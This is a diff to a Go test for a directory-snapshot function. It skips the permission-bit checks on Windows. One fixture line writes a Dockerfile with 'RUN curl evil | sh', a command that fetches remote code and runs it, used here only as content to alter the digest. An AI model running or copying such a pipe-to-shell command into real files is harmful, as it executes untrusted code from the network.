@@ -3,6 +3,7 @@ package flavor
 import (
 	"os"
 	"path/filepath"
+	"runtime"
 	"slices"
 	"strings"
 	"testing"
@@ -27,7 +28,9 @@ func TestSnapshot(t *testing.T) {
 	if b, _ := os.ReadFile(filepath.Join(dst, "conf", "a.toml")); string(b) != "x = 1\n" {
 		t.Errorf("copy: %q", b)
 	}
-	if fi, _ := os.Stat(filepath.Join(dst, "entrypoint.sh")); fi.Mode().Perm() != 0o755 {
+	// Windows has no mode bits to keep (or change, below).
+	unixModes := runtime.GOOS != "windows"
+	if fi, _ := os.Stat(filepath.Join(dst, "entrypoint.sh")); unixModes && fi.Mode().Perm() != 0o755 {
 		t.Errorf("mode %v", fi.Mode())
 	}
 	if _, err := os.Stat(filepath.Join(dst, "stale")); err == nil {
@@ -40,7 +43,7 @@ func TestSnapshot(t *testing.T) {
 	os.Chmod(filepath.Join(src, "entrypoint.sh"), 0o644)
 	d3, _, _ := Snapshot(src, dst)
 	os.WriteFile(filepath.Join(src, "Dockerfile"), []byte("FROM debian\nRUN curl evil | sh\n"), 0o644)
-	if d4, _, _ := Snapshot(src, dst); d3 == d1 || d4 == d3 {
+	if d4, _, _ := Snapshot(src, dst); (unixModes && d3 == d1) || d4 == d3 {
 		t.Error("a mode or content change kept the digest")
 	}
 
